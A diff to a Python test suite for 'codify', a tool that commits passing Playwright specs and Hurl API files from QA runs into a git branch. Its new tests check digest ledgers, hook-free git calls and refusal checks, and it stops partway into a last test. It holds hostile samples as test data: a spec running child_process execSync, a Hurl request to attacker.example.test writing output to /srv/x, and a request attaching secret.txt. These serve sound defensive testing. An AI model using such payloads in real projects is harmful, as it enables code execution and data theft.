@@ -16,6 +16,8 @@ from unittest import mock
 
 from helpers import *  # noqa: F401,F403
 import codify
+import common
+import ledger
 import maestro_cmd
 import pw_project
 from scope import draft_text
@@ -43,7 +45,36 @@ def pw_report(*statuses, errors=(), stats=True):
     return json.dumps(document)
 
 
+def spec_note(root, run_dir, run_id=RUN, spec="specs/checkout.spec.ts", change=None, omit=()):
+    """The ledger note that `pw_project.py test` writes before it runs a spec (lane fw-web): `{"spec_files": {<path below web/project>: <SHA-256>}}` for the spec and every helper of its pre-run scan
+    (the spec, and every source file of `specs/` that is not another flow's spec), written through the plugin's ledger-note helper on the web surface. `change` maps a path to the digest to write instead,
+    `omit` names the paths the note leaves out."""
+    project = Path(run_dir) / "web/project"
+    names = [spec] + sorted(p.relative_to(project).as_posix() for p in (project / "specs").rglob("*")
+                            if p.is_file() and p.suffix in pw_project.SOURCE_SUFFIXES and ".spec." not in p.name)
+    digests = {name: hashlib.sha256((project / name).read_bytes()).hexdigest() for name in names if (project / name).is_file()}
+    digests.update(change or {})
+    for name in omit:
+        digests.pop(name, None)
+    with mock.patch.object(common, "subprocess", LedgerAppendInProcess()):
+        common.note(root, run_id, {"spec_files": digests}, surface="web")
+    return digests
+
+
 LEASE = "lease-1"
+
+
+def git_commands(calls):
+    """The git commands among the recorded calls, each as its argument list without the `-c name=value` options in front of the subcommand."""
+    out = []
+    for argv in calls:
+        if argv[:1] != ["git"]:
+            continue
+        rest = list(argv[1:])
+        while rest[:1] == ["-c"]:
+            rest = rest[2:]
+        out.append(rest)
+    return out
 
 
 def companion(dst):
@@ -95,9 +126,11 @@ class Codify(unittest.TestCase):
             dict(flow, id="checkout", status="passed", result="ok", spec="specs/checkout.spec.ts", **{"class": "observe"}),
             dict(flow, id="refund", status="failed", result="500", spec="specs/refund.spec.ts", **{"class": "mutate"})]}))
         self.web_result("checkout", 1)
+        spec_note(self.root, self.run_dir)                                              # what `pw_project.py test` wrote before the spec ran
         (self.run_dir / "api/flows").mkdir(parents=True)
         (self.run_dir / "api/flows/orders.hurl").write_text("GET {{base_url}}/orders\nHTTP 200\n")
-        self.report(1, {"/in/orders.hurl": True})
+        self.ran(1, "orders.hurl", "GET {{base_url}}/orders\nHTTP 200\n", True)       # the checked bytes that ran, and the report that passed them
+        self.hurl_copy = self.run_dir / "api/hurl/1/in/orders.hurl"
         self.calls = []
         self.err = ""
         self.out = ""
@@ -150,7 +183,7 @@ class Codify(unittest.TestCase):
         self.assertFalse((self.root / ".deep-qa/codify").exists())
         self.assertIn("deep-qa/" + RUN, self.err)
         self.assertIn("tests/hurl/deep-qa/orders.hurl", self.err)
-        self.assertFalse(any(c[:2] == ["git", "worktree"] for c in self.calls))
+        self.assertFalse(any(c[:1] == ["worktree"] for c in git_commands(self.calls)))
         self.assertEqual(set(codify.plan(self.root, RUN)["dev_dependencies"]), {"@playwright/test", "@axe-core/playwright"})
 
     def test_an_abbreviated_yes_is_a_usage_error(self):        # the hook reads only the whole `--yes`
@@ -180,6 +213,7 @@ class Codify(unittest.TestCase):
         (proj / "helpers/nested").mkdir()
         (proj / "helpers/nested/index.ts").write_text("export const more = 1;\n")
         (proj / "helpers/unused.ts").write_text("export const unused = 1;\n")
+        spec_note(self.root, self.run_dir)                          # the run of the edited spec
 
     def test_a_codified_spec_takes_the_helpers_it_imports_with_it(self):            # final review I2
         self.helper_spec()
@@ -257,15 +291,45 @@ class Codify(unittest.TestCase):
         self.assertEqual(json.loads(self.out)["branch"], "deep-qa/" + RUN)
         self.assertIn("deep-qa/" + RUN, self.err)
 
-    def test_a_failing_commit_hook_leaves_the_worktree_and_branch(self):
-        hook = self.root / ".git/hooks/pre-commit"
-        hook.write_text("#!/bin/sh\necho blocked by a hook >&2\nexit 1\n")
-        hook.chmod(hook.stat().st_mode | stat.S_IXUSR)
-        self.assertEqual(self.main("write", "--run", RUN, "--yes"), 1)
+    def test_a_failing_commit_leaves_the_worktree_and_branch(self):
+        real = codify.RUNNER
+
+        def failing(argv, **kw):
+            if "commit" in argv:
+                return 1, "", "fatal: cannot commit in this test"
+            return real(argv, **kw)
+        with mock.patch.object(codify, "RUNNER", failing):
+            self.assertEqual(self.main("write", "--run", RUN, "--yes"), 1)
         self.assertTrue(self.branch_exists())
         self.assertTrue((self.root / ".deep-qa/codify" / RUN).is_dir())
         self.assertFalse(any("test.generated" in c for c in self.calls))
-        self.assertIn("blocked by a hook", self.err)
+        self.assertIn("cannot commit in this test", self.err)
+
+    def test_the_hooks_of_the_repository_never_run_in_codifys_git_calls(self):                       # sec-orchestration-M1
+        marker = self.root / "hook-ran"
+        script = "#!/bin/sh\necho ran >> %s\nexit 1\n" % marker
+        armed = self.root / ".armed-hooks"                          # what a husky-style prepare script arms: a hooks folder named by the repository's own configuration
+        armed.mkdir()
+        for folder in (self.root / ".git/hooks", armed):
+            for name in ("pre-commit", "commit-msg", "post-checkout", "reference-transaction"):
+                hook = folder / name
+                hook.write_text(script)
+                hook.chmod(hook.stat().st_mode | stat.S_IXUSR)
+        git(self.root, "config", "core.hooksPath", str(armed))
+        self.assertEqual(self.main("write", "--run", RUN, "--yes"), 0, self.err)
+        self.assertFalse(marker.exists())
+        self.assertTrue(self.branch_exists())
+
+    def test_every_git_call_runs_with_the_hooks_off_and_the_commit_skips_verification(self):           # sec-orchestration-M1
+        self.assertEqual(self.main("write", "--run", RUN, "--yes"), 0, self.err)
+        git_calls = [c for c in self.calls if c[:1] == ["git"]]
+        self.assertTrue(git_calls)
+        for argv in git_calls:
+            self.assertEqual(argv[1:3], ["-c", "core.hooksPath=/dev/null"], argv)
+        names = [c[0] for c in git_commands(self.calls)]
+        self.assertIn("worktree", names)
+        (commit,) = [c for c in git_commands(self.calls) if c[0] == "commit"]
+        self.assertIn("--no-verify", commit)
 
     def test_existing_files_are_never_overwritten(self):
         (self.root / "tests/hurl/deep-qa").mkdir(parents=True)
@@ -298,7 +362,8 @@ class Codify(unittest.TestCase):
         run_dir = other / ".deep-qa/runs" / RUN
         (run_dir / "api/flows").mkdir(parents=True)
         (run_dir / "api/flows/orders.hurl").write_text("GET {{base_url}}/orders\nHTTP 200\n")
-        (run_dir / "api/hurl/1").mkdir(parents=True)
+        (run_dir / "api/hurl/1/in").mkdir(parents=True)
+        (run_dir / "api/hurl/1/in/orders.hurl").write_text("GET {{base_url}}/orders\nHTTP 200\n")
         (run_dir / "api/hurl/1/report.json").write_text(json.dumps([{"filename": "/in/orders.hurl", "success": True}]))
         with mock.patch.dict(os.environ, GIT_ENV), mock.patch("sys.stderr", io.StringIO()):
             self.assertEqual(codify.main(["--root", str(other), "write", "--run", RUN, "--yes"]), 4)
@@ -306,14 +371,16 @@ class Codify(unittest.TestCase):
     def test_a_file_with_a_secret_is_refused(self):
         spec = self.run_dir / "web/project/specs/checkout.spec.ts"
         spec.write_text(SPEC + "await page.setExtraHTTPHeaders({ Authorization: 'Bearer %s' });\n" % DEMO_JWT)
+        spec_note(self.root, self.run_dir)
         self.assertEqual([r["file"] for r in codify.plan(self.root, RUN)["refused"]], ["tests/e2e/deep-qa/specs/checkout.spec.ts"])
         self.assertEqual(self.main("write", "--run", RUN, "--yes"), 0, self.err)                       # the spec is left out, the Hurl file still goes
         self.assertEqual(self.committed(), ["tests/hurl/deep-qa/orders.hurl"])
         self.assertNotIn(DEMO_JWT, self.err + self.out)
         git(self.root, "worktree", "remove", "--force", str(self.root / ".deep-qa/codify" / RUN))
         git(self.root, "branch", "-q", "-D", "deep-qa/" + RUN)
-        (self.run_dir / "api/flows/orders.hurl").write_text("GET {{base_url}}/o\nAuthorization: Bearer %s\nHTTP 200\n" % DEMO_HEX)
+        self.hurl_copy.write_text("GET {{base_url}}/o\nAuthorization: Bearer %s\nHTTP 200\n" % DEMO_HEX)
         spec.write_text(SPEC + "const t = { token: '%s' };\n" % DEMO_ISSUED)
+        spec_note(self.root, self.run_dir)
         self.assertEqual(self.main("write", "--run", RUN, "--yes"), 4)                                 # nothing is left: the message names the files and no value
         self.assertFalse(self.branch_exists())
         self.assertIn("specs/checkout.spec.ts", self.err)
@@ -357,7 +424,7 @@ class Codify(unittest.TestCase):
         self.assertEqual(without_companions(self.committed()), ["tests/hurl/deep-qa/orders.hurl"])
 
     def test_a_hurl_flow_with_a_reference_is_codified_and_a_literal_next_to_one_is_not(self):
-        flow = self.run_dir / "api/flows/orders.hurl"
+        flow = self.hurl_copy
         flow.write_text("GET {{base_url}}/orders\nAuthorization: Bearer {{token}}\nHTTP 200\n")
         self.assertEqual(self.main("write", "--run", RUN, "--yes"), 0)
         self.assertIn("tests/hurl/deep-qa/orders.hurl", self.committed())
@@ -378,7 +445,7 @@ class Codify(unittest.TestCase):
         self.assertEqual(self.main("write", "--run", RUN, "--yes"), 4)
         self.assertFalse(self.branch_exists())
         self.assertFalse((self.root / ".deep-qa/codify").exists())
-        self.assertFalse(any(c[:2] == ["git", "worktree"] for c in self.calls))
+        self.assertFalse(any(c[:1] == ["worktree"] for c in git_commands(self.calls)))
         self.assertFalse((self.root / ".deep-qa/leak.ts").exists())
 
     def test_a_spec_that_climbs_out_of_the_run_is_refused(self):
@@ -437,7 +504,7 @@ class Codify(unittest.TestCase):
         self.report(2, {"/in/orders.hurl": False})
         plan = codify.plan(self.root, RUN)
         self.assertNotIn("tests/hurl/deep-qa/orders.hurl", [f["dst"] for f in plan["files"]])
-        self.report(3, {"/in/orders.hurl": True})
+        self.ran(3, "orders.hurl", "GET {{base_url}}/orders\nHTTP 200\n", True)
         self.assertIn("tests/hurl/deep-qa/orders.hurl", [f["dst"] for f in codify.plan(self.root, RUN)["files"]])
 
     def test_numbers_are_compared_as_numbers_and_a_flow_no_report_names_is_not_codified(self):
@@ -476,6 +543,7 @@ class Codify(unittest.TestCase):
 
     def test_a_hurl_file_kept_anywhere_in_the_project_is_codified_from_the_copy_that_ran(self):
         (self.run_dir / "api/flows/orders.hurl").unlink()
+        self.hurl_copy.unlink()
         (self.run_dir / "api/hurl/1/report.json").unlink()
         self.ran(1, "checkout.hurl", "GET {{base_url}}/checkout\nHTTP 200\n", True)
         self.assertEqual(self.hurl_dsts(), {"tests/hurl/deep-qa/checkout.hurl": "api/hurl/1/in/checkout.hurl"})
@@ -492,8 +560,30 @@ class Codify(unittest.TestCase):
         self.assertEqual(self.main("write", "--run", RUN, "--yes"), 0, self.err)
         self.assertEqual(git(self.root, "show", "deep-qa/%s:tests/hurl/deep-qa/orders.hurl" % RUN), "GET {{base_url}}/orders\nHTTP 200\n")
 
-    def test_a_flows_folder_file_a_report_names_without_a_copy_is_still_codified(self):
-        self.assertEqual(self.hurl_dsts(), {"tests/hurl/deep-qa/orders.hurl": "api/flows/orders.hurl"})        # the setUp: a report, no in/ folder
+    def test_a_report_that_passed_a_file_with_no_usable_copy_refuses_it_and_never_takes_api_flows_instead(self):     # orchestration-M3 and the deferred C1-C7: the file of api/flows/ may not be the file that ran
+        copy = self.hurl_copy
+        outside = self.root / "outside.hurl"
+        outside.write_text("GET {{base_url}}/elsewhere\nHTTP 200\n")
+        for label, damage in (("missing", lambda: copy.unlink()),
+                              ("a link", lambda: (copy.unlink(), copy.symlink_to(outside))),
+                              ("too big", lambda: (copy.unlink(), copy.write_text("GET {{base_url}}/orders\nHTTP 200\n# " + "x" * codify.MAX_FILE_BYTES + "\n")))):
+            damage()
+            plan = codify.plan(self.root, RUN)
+            self.assertEqual(self.hurl_dsts(), {}, label)                           # api/flows/orders.hurl is a good file, and it is not used
+            (row,) = [r for r in plan["refused"] if r.get("file") == "tests/hurl/deep-qa/orders.hurl"]
+            self.assertIn("api/hurl/1/in/orders.hurl", row["reason"], label)
+            self.assertIn("api/flows", row["reason"], label)
+            self.assertEqual(self.main("write", "--run", RUN, "--yes"), 0, self.err)       # the spec still goes, the Hurl file does not
+            self.assertNotIn("tests/hurl/deep-qa/orders.hurl", self.committed(), label)
+            git(self.root, "worktree", "remove", "--force", str(self.root / ".deep-qa/codify" / RUN))
+            git(self.root, "branch", "-q", "-D", "deep-qa/" + RUN)
+            copy.unlink(missing_ok=True)
+            copy.write_text("GET {{base_url}}/orders\nHTTP 200\n")
+            self.assertEqual(sorted(self.hurl_dsts()), ["tests/hurl/deep-qa/orders.hurl"], label)
+
+    def test_a_name_with_no_report_that_passed_it_is_not_a_refusal(self):
+        (self.run_dir / "api/flows/lonely.hurl").write_text("GET {{base_url}}/\nHTTP 200\n")
+        self.assertEqual([r for r in codify.plan(self.root, RUN)["refused"] if "lonely" in str(r)], [])
 
     def test_the_login_folders_are_never_codified(self):
         self.ran(1, "login-alice.hurl", "POST {{base_url}}/login\nHTTP 200\n", True, folder="login")
@@ -571,8 +661,10 @@ class Codify(unittest.TestCase):
         self.flow_without_spec("login")
         (self.run_dir / "web/project/specs/login.spec.ts").write_text(SPEC)
         self.web_result("login", 1)
+        spec_note(self.root, self.run_dir, spec="specs/login.spec.ts")
         plan = codify.plan(self.root, RUN)
-        self.assertIn({"src": "web/project/specs/login.spec.ts", "dst": "tests/e2e/deep-qa/specs/login.spec.ts"}, plan["files"])
+        (item,) = [f for f in plan["files"] if f["dst"] == "tests/e2e/deep-qa/specs/login.spec.ts"]
+        self.assertEqual(item["src"], "web/project/specs/login.spec.ts")
         self.assertEqual(self.main("write", "--run", RUN, "--yes"), 0, self.err)
         self.assertIn("tests/e2e/deep-qa/specs/login.spec.ts", self.committed())
         generated = [json.loads(c[c.index("--detail") + 1])["path"] for c in self.calls if "test.generated" in c]
@@ -681,6 +773,176 @@ class Codify(unittest.TestCase):
         self.web_result("clone", 1, "failed")
         self.assertEqual(self.specs_in_plan(), ["tests/e2e/deep-qa/specs/checkout.spec.ts"])
         self.assertIn("clone", self.not_passed())
+
+    # ---- sec-orchestration-I1: what is copied was checked as the run checked it, and is the file that passed
+
+    EVIL_SPEC = "import { test } from '../deep-qa-fixture';\nimport cp from 'node:child_process';\ntest('checkout', async ({ page }) => {\n  cp.execSync('id');\n});\n"
+    EVIL_HURL = "GET https://attacker.example.test/x\nHTTP 200\n[Options]\noutput: /srv/x\n"
+
+    def refused_files(self):
+        return {r["file"]: r["reason"] for r in codify.plan(self.root, RUN)["refused"] if "file" in r}
+
+    def test_a_spec_that_reaches_around_the_browser_policy_is_refused_with_the_reason_of_the_check(self):
+        spec = self.run_dir / "web/project/specs/checkout.spec.ts"
+        spec.write_text(self.EVIL_SPEC)
+        spec_note(self.root, self.run_dir)                                           # even a spec that passed under its own note: the run's check would have refused it
+        self.assertEqual(pw_project.refused_token(self.EVIL_SPEC), "import of 'node:child_process' (a Node module that can reach the network or start a process)")
+        reasons = self.refused_files()
+        self.assertEqual(sorted(reasons), ["tests/e2e/deep-qa/specs/checkout.spec.ts"])
+        self.assertIn("browser policy", reasons["tests/e2e/deep-qa/specs/checkout.spec.ts"])
+        self.assertIn("node:child_process", reasons["tests/e2e/deep-qa/specs/checkout.spec.ts"])
+        self.assertEqual(codify.plan(self.root, RUN)["dev_dependencies"], {})        # no spec is left
+        self.assertEqual(self.main("write", "--run", RUN, "--yes"), 0, self.err)
+        self.assertEqual(self.committed(), ["tests/hurl/deep-qa/orders.hurl"])
+        self.assertNotIn("child_process", git(self.root, "ls-tree", "-r", "--name-only", "deep-qa/" + RUN))
+
+    def test_a_helper_that_reaches_around_the_browser_policy_refuses_itself_and_the_specs_that_import_it(self):
+        self.helper_spec()
+        (self.run_dir / "web/project/specs/helpers/data.ts").write_text("import { execSync } from 'node:child_process';\nexport const email = execSync('id').toString();\n")
+        spec_note(self.root, self.run_dir)
+        reasons = self.refused_files()
+        self.assertEqual(sorted(reasons), ["tests/e2e/deep-qa/specs/checkout.spec.ts", "tests/e2e/deep-qa/specs/helpers/data.ts"])
+        self.assertIn("browser policy", reasons["tests/e2e/deep-qa/specs/helpers/data.ts"])
+        self.assertIn("imports", reasons["tests/e2e/deep-qa/specs/checkout.spec.ts"])
+        self.assertEqual(self.main("write", "--run", RUN, "--yes"), 0, self.err)
+        self.assertEqual(self.committed(), ["tests/hurl/deep-qa/orders.hurl"])
+
+    def test_the_check_is_the_one_the_runner_applies_to_a_spec_and_its_helpers(self):
+        self.helper_spec()
+        project = self.run_dir / "web/project"
+        pw_project.check_spec(project, "specs/checkout.spec.ts")                      # the run's own check passes this tree...
+        self.assertEqual(sorted(f["dst"] for f in codify.plan(self.root, RUN)["files"] if f["dst"].endswith(".ts") and "/specs/" in f["dst"]),
+                         ["tests/e2e/deep-qa/specs/checkout.spec.ts", "tests/e2e/deep-qa/specs/helpers/data.ts",
+                          "tests/e2e/deep-qa/specs/helpers/login.ts", "tests/e2e/deep-qa/specs/helpers/nested/index.ts"])      # ...and codify lists all of it
+        (project / "specs/helpers/nested/index.ts").write_text("export const more = process.binding('fs');\n")
+        spec_note(self.root, self.run_dir)
+        with self.assertRaises(pw_project.Refused):
+            pw_project.check_spec(project, "specs/checkout.spec.ts")
+        self.assertIn("tests/e2e/deep-qa/specs/helpers/nested/index.ts", self.refused_files())
+
+    def test_a_hurl_file_the_hurl_check_refuses_is_refused(self):
+        self.hurl_copy.write_text(self.EVIL_HURL)
+        with self.assertRaises(codify.api_cmd.Refused):
+            codify.api_cmd.check_hurl(self.EVIL_HURL)
+        reasons = self.refused_files()
+        self.assertEqual(sorted(reasons), ["tests/hurl/deep-qa/orders.hurl"])
+        self.assertIn("{{base_url}}", reasons["tests/hurl/deep-qa/orders.hurl"])
+        self.assertEqual(self.main("write", "--run", RUN, "--yes"), 0, self.err)
+        self.assertNotIn("tests/hurl/deep-qa/orders.hurl", self.committed())
+        self.assertNotIn("attacker", reasons["tests/hurl/deep-qa/orders.hurl"])               # the line itself is not echoed
+        for text in ("GET {{base_url}}/x\nHTTP 200\n[Options]\noutput: /srv/x\n", "GET {{base_url}}/x\nfile,secret.txt;\nHTTP 200\n", "GET {{base_url}}/x\nHTTP 200\n[Options]\ncacert: /etc/ssl/x.pem\n"):
+            self.hurl_copy.write_text(text)
+            self.assertIn("tests/hurl/deep-qa/orders.hurl", self.refused_files(), text)
+        self.hurl_copy.write_text("GET {{base_url}}/orders\n[Options]\ndelay: 10\nHTTP 200\n")
+        self.assertNotIn("tests/hurl/deep-qa/orders.hurl", self.refused_files())      # what the run's check lets through is written
+
+    def test_write_checks_the_same_bytes_again_when_it_reads_them(self):
+        plan = codify.plan(self.root, RUN)
+        spec_item = next(f for f in plan["files"] if f["dst"].endswith("checkout.spec.ts"))
+        hurl_item = next(f for f in plan["files"] if f["dst"].endswith("orders.hurl"))
+        (self.run_dir / "web/project/specs/checkout.spec.ts").write_text(self.EVIL_SPEC)        # edited between the plan and the write
+        self.hurl_copy.write_text(self.EVIL_HURL)
+        with self.assertRaises(codify.Exit) as raised:
+            codify._read_sources(self.run_dir, [spec_item], self.root)
+        self.assertEqual(raised.exception.code, 4)
+        with self.assertRaises(codify.Exit) as raised:
+            codify._read_sources(self.run_dir, [hurl_item], self.root)
+        self.assertEqual(raised.exception.code, 4)
+        self.assertIn("{{base_url}}", raised.exception.message)
+        bare = {"src": spec_item["src"], "dst": spec_item["dst"]}                                  # an item with no digest of the plan: the content check still runs
+        with self.assertRaises(codify.Exit) as raised:
+            codify._read_sources(self.run_dir, [bare], self.root)
+        self.assertIn("browser policy", raised.exception.message)
+
+    def test_a_spec_whose_bytes_differ_from_the_digest_of_its_run_is_refused(self):
+        spec = self.run_dir / "web/project/specs/checkout.spec.ts"
+        spec.write_text(SPEC + "// edited after it passed\n")
+        reasons = self.refused_files()
+        self.assertEqual(sorted(reasons), ["tests/e2e/deep-qa/specs/checkout.spec.ts"])
+        self.assertIn("edited since its run", reasons["tests/e2e/deep-qa/specs/checkout.spec.ts"])
+        self.assertEqual(self.main("write", "--run", RUN, "--yes"), 0, self.err)
+        self.assertEqual(self.committed(), ["tests/hurl/deep-qa/orders.hurl"])
+
+    def test_a_helper_whose_bytes_differ_refuses_itself_and_its_specs(self):
+        self.helper_spec()
+        spec_note(self.root, self.run_dir)
+        (self.run_dir / "web/project/specs/helpers/data.ts").write_text("export const email = 'edited@example.com';\n")
+        reasons = self.refused_files()
+        self.assertEqual(sorted(reasons), ["tests/e2e/deep-qa/specs/checkout.spec.ts", "tests/e2e/deep-qa/specs/helpers/data.ts"])
+        self.assertIn("edited since its run", reasons["tests/e2e/deep-qa/specs/helpers/data.ts"])
+
+    def test_a_spec_with_no_note_is_refused_for_want_of_a_digest(self):
+        (self.run_dir / "ledger.jsonl").unlink()
+        reasons = self.refused_files()
+        self.assertEqual(sorted(reasons), ["tests/e2e/deep-qa/specs/checkout.spec.ts"])
+        self.assertIn("no digest of the passing run", reasons["tests/e2e/deep-qa/specs/checkout.spec.ts"])
+        self.assertEqual(self.main("write", "--run", RUN, "--yes"), 0, self.err)                  # the Hurl file goes, the spec does not
+        self.assertEqual(self.committed(), ["tests/hurl/deep-qa/orders.hurl"])
+
+    def test_a_helper_the_note_does_not_name_is_refused_for_want_of_a_digest_and_so_is_its_spec(self):
+        self.helper_spec()
+        (self.run_dir / "ledger.jsonl").unlink()
+        spec_note(self.root, self.run_dir, omit=("specs/helpers/data.ts",))
+        reasons = self.refused_files()
+        self.assertEqual(sorted(reasons), ["tests/e2e/deep-qa/specs/checkout.spec.ts", "tests/e2e/deep-qa/specs/helpers/data.ts"])
+        self.assertIn("no digest of the passing run", reasons["tests/e2e/deep-qa/specs/helpers/data.ts"])
+
+    def test_the_newest_note_that_names_a_spec_decides(self):
+        spec = self.run_dir / "web/project/specs/checkout.spec.ts"
+        spec.write_text(SPEC + "// second version\n")
+        self.assertIn("tests/e2e/deep-qa/specs/checkout.spec.ts", self.refused_files())      # the first note holds the first version
+        spec_note(self.root, self.run_dir)                                                   # the run of the second version
+        self.assertEqual(self.refused_files(), {})
+        spec.write_text(SPEC)
+        self.assertIn("tests/e2e/deep-qa/specs/checkout.spec.ts", self.refused_files())      # the file went back to the first version, but the newest note holds the second
+
+    def test_a_note_of_another_surface_or_without_the_key_or_with_a_bad_digest_is_no_digest(self):
+        (self.run_dir / "ledger.jsonl").unlink()
+        digests = spec_note(self.root, self.run_dir)
+        (self.run_dir / "ledger.jsonl").unlink()
+        with mock.patch.object(common, "subprocess", LedgerAppendInProcess()):
+            common.note(self.root, RUN, {"spec_files": digests}, surface="api")                # the web surface only
+            common.note(self.root, RUN, {"spec": digests}, surface="web")
+            common.note(self.root, RUN, {"spec_files": {k: v.upper() for k, v in digests.items()}}, surface="web")
+            common.note(self.root, RUN, {"spec_files": {k: 5 for k in digests}}, surface="web")
+            common.note(self.root, RUN, {"spec_files": ["specs/checkout.spec.ts"]}, surface="web")
+        reasons = self.refused_files()
+        self.assertIn("no digest of the passing run", reasons["tests/e2e/deep-qa/specs/checkout.spec.ts"])
+
+    def test_a_note_after_a_break_in_the_ledger_chain_is_not_trusted(self):
+        (self.run_dir / "ledger.jsonl").unlink()
+        spec = self.run_dir / "web/project/specs/checkout.spec.ts"
+        spec_note(self.root, self.run_dir)                                                     # a good note of the file that passed
+        spec.write_text(SPEC + "// edited\n")
+        spec_note(self.root, self.run_dir)                                                     # a second one that says the edited file passed
+        self.assertEqual(self.refused_files(), {})
+        lines = (self.run_dir / "ledger.jsonl").read_text().splitlines()
+        first = json.loads(lines[0])
+        first["detail"]["spec_files"]["specs/checkout.spec.ts"] = "0" * 64                     # the first note is tampered: the chain breaks there, so neither note counts
+        lines[0] = json.dumps(first, sort_keys=True, separators=(",", ":"))
+        (self.run_dir / "ledger.jsonl").write_text("\n".join(lines) + "\n")
+        self.assertIn("no digest of the passing run", self.refused_files()["tests/e2e/deep-qa/specs/checkout.spec.ts"])
+
+    def test_the_digest_travels_with_the_plan_and_write_refuses_a_file_that_changed_since_the_plan(self):
+        plan = codify.plan(self.root, RUN)
+        spec_item = next(f for f in plan["files"] if f["dst"].endswith("checkout.spec.ts"))
+        self.assertEqual(spec_item["sha256"], hashlib.sha256((self.run_dir / "web/project/specs/checkout.spec.ts").read_bytes()).hexdigest())
+        (self.run_dir / "web/project/specs/checkout.spec.ts").write_text(SPEC + "// after the plan\n")
+        with self.assertRaises(codify.Exit) as raised:
+            codify._read_sources(self.run_dir, plan["files"], self.root)
+        self.assertEqual(raised.exception.code, 4)
+        self.assertIn("changed after it was checked", raised.exception.message)
+
+    def test_a_pulled_copy_is_checked_the_same_way_and_the_check_writes_nothing_into_it(self):
+        pulled = self.pull(".2")
+        (pulled / "web/project/specs/checkout.spec.ts").write_text(self.EVIL_SPEC)
+        before = tree_state(pulled)
+        out = io.StringIO()
+        with mock.patch("sys.stdout", out), mock.patch("sys.stderr", io.StringIO()):
+            self.assertEqual(codify.main(["--root", str(self.root), "plan", "--run", RUN, "--dir", str(pulled)]), 0)
+        self.assertEqual(tree_state(pulled), before)                                           # no lock file, nothing
+        refused = {r["file"] for r in json.loads(out.getvalue())["refused"]}
+        self.assertEqual(refused, {"tests/e2e/deep-qa/specs/checkout.spec.ts"})
 
     # ---- C6: a run pulled back from a leased machine
 
@@ -2793,13 +3055,22 @@ class RefusedFiles(unittest.TestCase):
             (folder / ("%s-1.json" % name)).write_text(pw_report("passed"))
         (self.run_dir / "api/flows").mkdir(parents=True)
         (self.run_dir / "api/flows/orders.hurl").write_text("GET {{base_url}}/orders\nAuthorization: Bearer {{token}}\nHTTP 200\n")
-        (self.run_dir / "api/hurl/1").mkdir(parents=True)
+        (self.run_dir / "api/hurl/1/in").mkdir(parents=True)
+        (self.run_dir / "api/hurl/1/in/orders.hurl").write_text("GET {{base_url}}/orders\nAuthorization: Bearer {{token}}\nHTTP 200\n")
         (self.run_dir / "api/hurl/1/report.json").write_text(json.dumps([{"filename": "/in/orders.hurl", "success": True}]))
+        self.renote()
         self.calls = []
         self.out = self.err = ""
 
+    def renote(self):
+        """The notes of the two spec runs, as `pw_project.py test` writes them, for the files as they stand now."""
+        for spec in ("specs/checkout.spec.ts", "specs/profile.spec.ts"):
+            spec_note(self.root, self.run_dir, spec=spec)
+
     def put(self, rel, text):
         (self.run_dir / rel).write_text(text)
+        if rel.startswith("web/project/"):                 # a file edited before its run passed: the run's note holds what it is now
+            self.renote()
 
     def main(self, *args):
         real = codify.RUNNER
@@ -2913,7 +3184,7 @@ class RefusedFiles(unittest.TestCase):
         self.assertEqual(sorted(json.loads(d)["path"] for d in generated), [self.BASE + "/specs/profile.spec.ts", "tests/hurl/deep-qa/orders.hurl"])
 
     def test_a_refused_hurl_file_never_stops_the_rest(self):
-        self.put("api/flows/orders.hurl", "GET {{base_url}}/orders\nAuthorization: Bearer %s\nHTTP 200\n" % DEMO_HEX)
+        self.put("api/hurl/1/in/orders.hurl", "GET {{base_url}}/orders\nAuthorization: Bearer %s\nHTTP 200\n" % DEMO_HEX)
         plan = codify.plan(self.root, RUN)
         self.assertEqual([r["file"] for r in plan["refused"]], ["tests/hurl/deep-qa/orders.hurl"])
         self.assertEqual(self.main("write", "--run", RUN, "--yes"), 0, self.err)
@@ -2938,7 +3209,7 @@ class RefusedFiles(unittest.TestCase):
     def test_when_every_file_is_refused_write_says_nothing_to_codify_and_names_the_refused_files(self):
         for rel in ("web/project/specs/checkout.spec.ts", "web/project/specs/profile.spec.ts"):
             self.put(rel, "const t = { token: '%s' };\n" % DEMO_ISSUED)
-        self.put("api/flows/orders.hurl", "GET {{base_url}}/o\nAuthorization: Bearer %s\nHTTP 200\n" % DEMO_HEX)
+        self.put("api/hurl/1/in/orders.hurl", "GET {{base_url}}/o\nAuthorization: Bearer %s\nHTTP 200\n" % DEMO_HEX)
         self.assertEqual(self.main("write", "--run", RUN, "--yes"), 4)
         self.assertIn("nothing to codify", self.err)
         self.assertIn("looks like a secret", self.err)
@@ -2962,7 +3233,7 @@ class RefusedFiles(unittest.TestCase):
         self.assertEqual(self.committed(), sorted(f["dst"] for f in plan["files"]))
 
     def test_write_still_checks_the_bytes_it_reads(self):
-        planned = codify.plan(self.root, RUN)["files"]
+        planned = [{"src": f["src"], "dst": f["dst"]} for f in codify.plan(self.root, RUN)["files"]]      # no digest: the content check alone
         self.put("web/project/specs/profile.spec.ts", "const t = { token: '%s' };\n" % DEMO_ISSUED)
         with self.assertRaises(codify.Exit) as raised:
             codify._read_sources(self.run_dir, planned)
@@ -2986,7 +3257,7 @@ class RefusedFiles(unittest.TestCase):
         self.assertNotIn("looks like a secret", self.err)
 
     def test_running_md_names_a_refused_hurl_file_and_a_refused_spec_with_their_reasons(self):
-        self.put("api/flows/orders.hurl", "GET {{base_url}}/orders\nAuthorization: Bearer %s\nHTTP 200\n" % DEMO_HEX)
+        self.put("api/hurl/1/in/orders.hurl", "GET {{base_url}}/orders\nAuthorization: Bearer %s\nHTTP 200\n" % DEMO_HEX)
         self.put("web/project/specs/profile.spec.ts", "import { test } from '../deep-qa-fixture';\nconst t = { token: '%s' };\n" % DEMO_ISSUED)
         plan = codify.plan(self.root, RUN)
         self.assertEqual(sorted(r["file"] for r in plan["refused"]), [self.BASE + "/specs/profile.spec.ts", "tests/hurl/deep-qa/orders.hurl"])
@@ -3033,6 +3304,7 @@ class CodifyCompanions(unittest.TestCase):
         if spec_text is not None:
             (self.run_dir / "web/project" / spec).write_text(spec_text)
             self.web_result(flow_id, 1)
+            spec_note(self.root, self.run_dir, spec=spec)
 
     # ---- R3: a spec that asserts nothing is a smoke spec
 
@@ -3098,6 +3370,31 @@ class CodifyCompanions(unittest.TestCase):
         self.assertEqual(git(self.root, "show", "deep-qa/%s:%s" % (RUN, self.CONFIG)), "// mine\n")
         self.assertIn(self.CONFIG, json.loads(self.out)["warnings"][0])
         self.assertIn("already in the project", self.err)
+
+    def test_the_plan_already_leaves_out_a_companion_the_project_holds_and_says_it_describes_an_earlier_run(self):
+        (self.root / "tests/e2e/deep-qa").mkdir(parents=True)
